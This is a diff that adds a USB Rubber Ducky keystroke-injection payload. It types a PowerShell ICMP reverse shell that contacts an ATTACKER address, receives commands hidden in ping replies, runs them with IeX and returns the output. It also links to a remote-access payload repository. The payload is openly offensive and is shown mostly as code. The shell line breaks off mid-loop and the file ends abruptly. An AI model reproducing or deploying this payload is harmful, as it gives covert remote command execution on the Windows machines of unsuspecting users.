@@ -1,0 +1,8 @@
+DEFINE ATTACKER '0.0.0.0'
+DEFINE WAIT 250
+DEFINE INSTALL TRUE
+DEFINE CLIENTLINK https://raw.githubusercontent.com/0i41E/usbrubberducky-payloads/master/payloads/library/remote_access/PingZhellDucky/PingZhellDucky.pl
+STRING ;$Delay=5;$BufferSize=128;$ICMPDucky=New-Object System.Net.NetworkInformation.Ping;$PingDuck=New-Object System.Net.NetworkInformation.PingOptions;$PingDuck.DontFragment = $True;$QuackAttack = ([text.encoding]::ASCII).GetBytes('Ducky@PS '+(gl).Path+'> ');$ICMPDucky.Send( ATTACKER ,60 * 1000, $QuackAttack, $PingDuck) | Out-Null;while ($true){$QuackAttack=([text.encoding]::ASCII).GetBytes('');$reply=$ICMPDucky.Send( ATTACKER ,60 * 1000, $QuackAttack, $PingDuck);if ($reply.Buffer){$response=([text.encoding]::ASCII).GetString($reply.Buffer);$result=(IeX -Command $response 2>&1 | Out-String );$QuackAttack = ([text.encoding]::ASCII).GetBytes($result);$index=[math]::floor($QuackAttack.length/$BufferSize);$i = 0;
+DELAY WAIT
+IF INSTALL THEN
+STRING Please insert device into a Windows machine or change the settings!
